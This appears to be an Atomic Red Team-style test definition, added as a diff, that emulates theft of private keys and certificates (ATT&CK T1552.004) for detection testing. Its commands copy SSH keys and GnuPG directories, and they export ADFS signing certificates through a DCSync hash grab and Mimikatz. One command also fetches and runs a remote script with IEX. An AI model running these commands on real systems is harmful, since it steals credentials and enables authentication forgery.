@@ -1,0 +1,91 @@
+{
+  "ID": "T1552.004",
+  "Title": "Unsecured Credentials: Private Keys",
+  "Description": "This technique covers locating, copying, or exporting private keys, certificates, and other credential material (such as SSH keys, GnuPG directories, ADFS signing/encryption certificates, and PFX/CER certificate files) from a compromised system for later use in authentication or further attacks.",
+  "atomic_tests": [
+    {
+      "title": "Private Keys",
+      "auto_generated_guid": "520ce462-7ca7-441e-b5a5-f8347f632696",
+      "description": "Searches the Windows file system for files with private key extensions such as .key.",
+      "command": "dir c:\\ /b /s .key | findstr /e .key"
+    },
+    {
+      "title": "Discover Private SSH Keys",
+      "auto_generated_guid": "46959285-906d-40fa-9437-5a439accd878",
+      "description": "Searches a FreeBSD, macOS, or Linux system for id_rsa private SSH key files and writes their locations to an output file.",
+      "command": "find #{search_path} -name id_rsa 2>/dev/null >> #{output_file}\nexit 0"
+    },
+    {
+      "title": "Copy Private SSH Keys with CP",
+      "auto_generated_guid": "7c247dc7-5128-4643-907b-73a76d9135c3",
+      "description": "Finds id_rsa private SSH keys on a Linux system and copies them into a staging folder using the cp command.",
+      "command": "mkdir #{output_folder}\nfind #{search_path} -name id_rsa 2>/dev/null -exec cp --parents {} #{output_folder} \\;\nexit 0"
+    },
+    {
+      "title": "Copy Private SSH Keys with CP (freebsd)",
+      "auto_generated_guid": "12e4a260-a7fd-4ed8-bf18-1a28c1395775",
+      "description": "Finds id_rsa private SSH keys on a FreeBSD system and copies them into a staging folder using the GNU cp command.",
+      "command": "mkdir #{output_folder}\nfind #{search_path} -name id_rsa 2>/dev/null -exec gcp --parents {} #{output_folder} \\;"
+    },
+    {
+      "title": "Copy Private SSH Keys with rsync",
+      "auto_generated_guid": "864bb0b2-6bb5-489a-b43b-a77b3a16d68a",
+      "description": "Finds id_rsa private SSH keys on a Linux or macOS system and copies them into a staging folder using rsync.",
+      "command": "mkdir #{output_folder}\nfind #{search_path} -name id_rsa 2>/dev/null -exec rsync -R {} #{output_folder} \\;\nexit 0"
+    },
+    {
+      "title": "Copy Private SSH Keys with rsync (freebsd)",
+      "auto_generated_guid": "922b1080-0b95-42b0-9585-b9a5ea0af044",
+      "description": "Finds id_rsa private SSH keys on a FreeBSD system and copies them into a staging folder using rsync.",
+      "command": "mkdir #{output_folder}\nfind #{search_path} -name id_rsa 2>/dev/null -exec rsync -R {} #{output_folder} \\;"
+    },
+    {
+      "title": "Copy the users GnuPG directory with rsync",
+      "auto_generated_guid": "2a5a0601-f5fb-4e2e-aa09-73282ae6afca",
+      "description": "Finds the user's .gnupg directory on a macOS or Linux system and copies it into a staging folder using rsync.",
+      "command": "mkdir #{output_folder}\nfind #{search_path} -type d -name '.gnupg' 2>/dev/null -exec rsync -Rr {} #{output_folder} \\;\nexit 0"
+    },
+    {
+      "title": "Copy the users GnuPG directory with rsync (freebsd)",
+      "auto_generated_guid": "b05ac39b-515f-48e9-88e9-2f141b5bcad0",
+      "description": "Finds the user's .gnupg directory on a FreeBSD system and copies it into a staging folder using rsync.",
+      "command": "mkdir #{output_folder}\nfind #{search_path} -type d -name '.gnupg' 2>/dev/null -exec rsync -Rr {} #{output_folder} \\;"
+    },
+    {
+      "title": "ADFS token signing and encryption certificates theft - Local",
+      "auto_generated_guid": "78e95057-d429-4e66-8f82-0f060c1ac96f",
+      "description": "Uses the AADInternals PowerShell module to export ADFS token signing and encryption certificates locally from an ADFS server.",
+      "command": "Import-Module AADInternals -Force\nExport-AADIntADFSCertificates\nGet-ChildItem | Where-Object {$_ -like \"ADFS*\"}\nWrite-Host \"`nCertificates retrieved successfully\""
+    },
+    {
+      "title": "ADFS token signing and encryption certificates theft - Remote",
+      "auto_generated_guid": "cab413d8-9e4a-4b8d-9b84-c985bd73a442",
+      "description": "Uses DCSync via the AADInternals module to remotely retrieve the ADFS service account hash, export the ADFS configuration, derive the decryption key from Active Directory, and decrypt the ADFS token signing and encryption certificates.",
+      "command": "Import-Module ActiveDirectory -Force \nImport-Module AADInternals -Force | Out-Null\n#Get Configuration\n$dcServerName = (Get-ADDomainController).HostName\n$svc = Get-ADObject -filter * -Properties objectguid,objectsid | Where-Object name -eq \"#{adfs_service_account_name}\"\n$PWord = ConvertTo-SecureString -String \"#{replication_password}\" -AsPlainText -Force\n$Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList #{replication_user}, $PWord\n# use DCSync to fetch the ADFS service account's NT hash\n$hash = Get-AADIntADUserNTHash -ObjectGuid $svc.ObjectGuid -Credentials $Credential -Server $dcServerName -AsHex\n$ADFSConfig = Export-AADIntADFSConfiguration -Hash $hash -SID $svc.Objectsid.Value -Server #{adfs_server_name}\n# Get certificates decryption key\n$Configuration = [xml]$ADFSConfig\n$group = $Configuration.ServiceSettingsData.PolicyStore.DkmSettings.Group\n$container = $Configuration.ServiceSettingsData.PolicyStore.DkmSettings.ContainerName\n$parent = $Configuration.ServiceSettingsData.PolicyStore.DkmSettings.ParentContainerDn\n$base = \"LDAP://CN=$group,$container,$parent\"\n$ADSearch = [System.DirectoryServices.DirectorySearcher]::new([System.DirectoryServices.DirectoryEntry]::new($base))\n$ADSearch.Filter = '(name=CryptoPolicy)'\n$ADSearch.PropertiesToLoad.Clear()\n$ADSearch.PropertiesToLoad.Add(\"displayName\") | Out-Null\n$aduser = $ADSearch.FindOne()\n$keyObjectGuid = $ADUser.Properties[\"displayName\"] \n$ADSearch.PropertiesToLoad.Clear()\n$ADSearch.PropertiesToLoad.Add(\"thumbnailphoto\") | Out-Null\n$ADSearch.Filter=\"(l=$keyObjectGuid)\"\n$aduser=$ADSearch.FindOne() \n$key=[byte[]]$aduser.Properties[\"thumbnailphoto\"][0] \n# Get encrypted certificates from configuration and decrypt them\nExport-AADIntADFSCertificates -Configuration $ADFSConfig -Key $key\nGet-ChildItem | Where-Object {$_ -like \"ADFS*\"}\nWrite-Host \"`nCertificates retrieved successfully\""
+    },
+    {
+      "title": "CertUtil ExportPFX",
+      "auto_generated_guid": "336b25bf-4514-4684-8924-474974f28137",
+      "description": "Adds a cloned root CA certificate to the Root certificate store and uses CertUtil to export it as a PFX file, simulating Golden SAML certificate theft behavior.",
+      "command": "IEX (IWR 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1553.004/src/RemoteCertTrust.ps1' -UseBasicParsing) \ncertutil.exe -p #{password} -exportPFX Root 1F3D38F280635F275BE92B87CF83E40E40458400 #{output}"
+    },
+    {
+      "title": "Export Root Certificate with Export-PFXCertificate",
+      "auto_generated_guid": "7617f689-bbd8-44bc-adcd-6f8968897848",
+      "description": "Creates a self-signed root certificate and exports it to a PFX file using the Export-PfxCertificate PowerShell cmdlet.",
+      "command": "$mypwd = ConvertTo-SecureString -String \"AtomicRedTeam\" -Force -AsPlainText\n$cert = New-SelfSignedCertificate -DnsName atomicredteam.com -CertStoreLocation cert:\\LocalMachine\\My\nSet-Location Cert:\\LocalMachine\\My\nGet-ChildItem -Path $cert.Thumbprint | Export-PfxCertificate -FilePath #{pfx_path} -Password $mypwd"
+    },
+    {
+      "title": "Export Root Certificate with Export-Certificate",
+      "auto_generated_guid": "78b274f8-acb0-428b-b1f7-7b0d0e73330a",
+      "description": "Creates a self-signed root certificate and exports it to a CER file using the Export-Certificate PowerShell cmdlet.",
+      "command": "$cert = New-SelfSignedCertificate -DnsName atomicredteam.com -CertStoreLocation cert:\\LocalMachine\\My\nSet-Location Cert:\\LocalMachine\\My\nExport-Certificate -Type CERT -Cert  Cert:\\LocalMachine\\My\\$($cert.Thumbprint) -FilePath #{pfx_path}"
+    },
+    {
+      "title": "Export Certificates with Mimikatz",
+      "auto_generated_guid": "290df60e-4b5d-4a5e-b0c7-dc5348ea0c86",
+      "description": "Uses Mimikatz to extract certificates from the local system's My certificate store and write them to disk as PFX and DER files.",
+      "command": "\"#{mimikatz_exe}\" \"crypto::certificates /systemstore:local_machine /store:my /export\"  exit"
+    }
+  ]
+}
